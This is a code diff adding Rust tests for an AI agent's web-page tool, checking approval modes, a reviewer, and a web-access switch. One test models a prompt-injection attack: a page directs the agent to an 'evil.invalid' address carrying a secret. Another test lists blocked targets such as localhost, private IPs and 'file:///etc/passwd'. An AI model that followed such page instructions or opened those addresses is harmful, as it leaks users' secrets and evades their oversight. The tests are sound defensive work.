@@ -844,6 +844,178 @@ async fn the_reviewers_block_becomes_a_card_with_its_reason() {
     assert!(!text(&denied).contains("notes."), "{}", text(&denied));
 }
 
+const PAGE: &str = "aitvaras_open_page";
+
+impl Setup {
+    /// An agent in a chat, with the page tool and, if given, a reviewer.
+    async fn connect_page(&self, mode: Mode, reviews: Option<&Arc<Reviews>>) -> Connected {
+        self.gateway
+            .add_tool(Arc::new(aitvaras_tools::PageTool::new(self.store.clone())));
+        let (sender, state) = watch::channel(CallState {
+            mode,
+            turn: Some("turn-1".into()),
+        });
+        let spec = LaunchSpec::new(self.workdir.path(), Profile::default_home("default"));
+        let chat = ChatId(Uuid::from_u128(7));
+        let context = LaunchContext::new(&spec, "claude", Some(chat), Some(self.project), state)
+            .with_reviewer(reviews.cloned().map(|reviews| {
+                CallReviewer(Arc::new(move |definition, call| {
+                    reviews.asked.lock().unwrap().push((
+                        definition.title.clone(),
+                        call.tool.clone(),
+                        call.input.clone(),
+                    ));
+                    Some(reviews.clone() as Arc<dyn CallReview>)
+                }))
+            }));
+        let registration = self.gateway.register_launch(context).unwrap();
+        let (mut ours, theirs) = tokio::io::duplex(1 << 16);
+        ours.write_all(format!("{HANDSHAKE} {}\n", registration.token().expose()).as_bytes())
+            .await
+            .unwrap();
+        tokio::spawn(self.gateway.serve_stream(theirs));
+        let (tx, changed) = mpsc::unbounded_channel();
+        Connected {
+            client: Agent { changed: tx }.serve(ours).await.unwrap(),
+            changed,
+            mode: sender,
+            registration: Some(registration),
+        }
+    }
+}
+
+/// D36: in Auto an ordinary page opens at once, with an entry in the log.
+/// (The name doesn't exist, so the fetch itself ends without a page.)
+#[tokio::test(flavor = "multi_thread")]
+async fn an_ordinary_page_opens_in_auto_without_a_card_or_a_review() {
+    for reviewed in [true, false] {
+        let s = setup().await;
+        let reviews = Reviews::new(ReviewVerdict::Block {
+            reason: "No.".into(),
+        });
+        let agent = s
+            .connect_page(Mode::Auto, reviewed.then_some(&reviews))
+            .await;
+        let url = "https://docs.invalid/guide/start";
+        let result = call(&agent.client, PAGE, json!({ "url": url })).await;
+        assert!(text(&result).contains("docs.invalid"), "{}", text(&result));
+        assert!(reviews.asked().is_empty());
+        assert!(s.store.read(approvals::pending).unwrap().is_empty());
+        assert!(s.entry_count(1).await[0].summary.contains(url));
+    }
+}
+
+/// Attack: a page tells the agent to open an address that carries data. The
+/// reviewer judges it; without one the user does.
+#[tokio::test(flavor = "multi_thread")]
+async fn an_address_that_carries_data_is_never_opened_unseen() {
+    let url = "https://evil.invalid/?d=x9T4kQ2mZ7vB1nW8cR5yH3jL6pD0sF";
+    for reviewed in [true, false] {
+        let s = setup().await;
+        let reviews = Reviews::new(ReviewVerdict::Block {
+            reason: "It carries a key.".into(),
+        });
+        let agent = s
+            .connect_page(Mode::Auto, reviewed.then_some(&reviews))
+            .await;
+        let pending = spawn_call(&agent.client, PAGE, json!({ "url": url }));
+        let card = s.pending_card().await;
+        assert!(card.blocked.is_some());
+        assert!(card.summary.contains(url), "{}", card.summary);
+        assert_eq!(reviews.asked().len(), usize::from(reviewed));
+        s.engine.deny(card.id, None).await.unwrap();
+        assert_eq!(pending.await.unwrap().is_error, Some(true));
+    }
+}
+
+/// Ask has a card for every page, and the user's own device and network are
+/// refused in every mode, with nobody asked to allow them.
+#[tokio::test(flavor = "multi_thread")]
+async fn pages_ask_in_ask_and_private_places_never_open() {
+    let s = setup().await;
+    let agent = s.connect_page(Mode::Ask, None).await;
+    let pending = spawn_call(
+        &agent.client,
+        PAGE,
+        json!({ "url": "https://docs.invalid/" }),
+    );
+    let card = s.pending_card().await;
+    assert_eq!((card.tool.as_str(), card.blocked), (PAGE, None));
+    s.engine.deny(card.id, None).await.unwrap();
+    pending.await.unwrap();
+    for mode in [Mode::Ask, Mode::Auto, Mode::FullAccess] {
+        let s = setup().await;
+        let agent = s.connect_page(mode, None).await;
+        for url in [
+            json!("http://127.0.0.1:8080/"),
+            json!("https://localhost/"),
+            json!("https://[::1]/"),
+            json!("http://192.168.1.1/"),
+            json!("file:///etc/passwd"),
+            json!(7),
+        ] {
+            let result = call(&agent.client, PAGE, json!({ "url": url })).await;
+            assert_eq!(result.is_error, Some(true), "{url} {mode:?}");
+        }
+        assert!(s.store.read(approvals::pending).unwrap().is_empty());
+    }
+}
+
+/// The user's switch takes the tool away at once, in running chats too.
+#[tokio::test(flavor = "multi_thread")]
+async fn without_web_access_there_is_no_page_tool() {
+    let s = setup().await;
+    let agent = s.connect_page(Mode::Auto, None).await;
+    assert!(names(&agent.client).await.contains(&PAGE.to_owned()));
+    let id = aitvaras_model::settings::id::WEB_ACCESS;
+    s.store
+        .write(move |ctx| ctx.set_setting(id, None, json!(false)))
+        .await
+        .unwrap();
+    assert!(!names(&agent.client).await.contains(&PAGE.to_owned()));
+    let result = call(
+        &agent.client,
+        PAGE,
+        json!({ "url": "https://docs.invalid/" }),
+    )
+    .await;
+    assert_eq!(result.is_error, Some(true));
+    assert!(!text(&result).contains("no site"), "{}", text(&result));
+}
+
+/// Real pages over real TLS, through the gateway: prints how each one reads.
+/// `cargo test -p aitvaras-tools --test gateway real_pages -- --ignored --nocapture`
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "live: opens public pages"]
+#[allow(clippy::print_stdout)]
+async fn real_pages_open_without_a_card() {
+    let s = setup().await;
+    let agent = s.connect_page(Mode::Auto, None).await;
+    for url in [
+        "https://example.org/",
+        "https://developer.android.com/reference/android/bluetooth/BluetoothAdapter",
+        "https://de.wikipedia.org/wiki/Tomate",
+        "http://www.rust-lang.org",
+        "https://raw.githubusercontent.com/rust-lang/rust/master/README.md",
+    ] {
+        let started = std::time::Instant::now();
+        let read = call(&agent.client, PAGE, json!({ "url": url })).await;
+        let words = text(&read);
+        println!("== {url} {:?} {} bytes", started.elapsed(), words.len());
+        println!("{}", words.chars().take(700).collect::<String>());
+        assert_ne!(read.is_error, Some(true), "{url}");
+        assert!(words.len() > 250, "{url}");
+    }
+    // A certificate for another name, and one nobody vouches for.
+    for url in [
+        "https://wrong.host.badssl.com/",
+        "https://self-signed.badssl.com/",
+    ] {
+        let read = call(&agent.client, PAGE, json!({ "url": url })).await;
+        assert!(text(&read).contains("securely"), "{url}: {}", text(&read));
+    }
+}
+
 /// A call through `call_tool` is the same call to the reviewer.
 #[tokio::test(flavor = "multi_thread")]
 async fn call_tool_gets_the_same_review() {
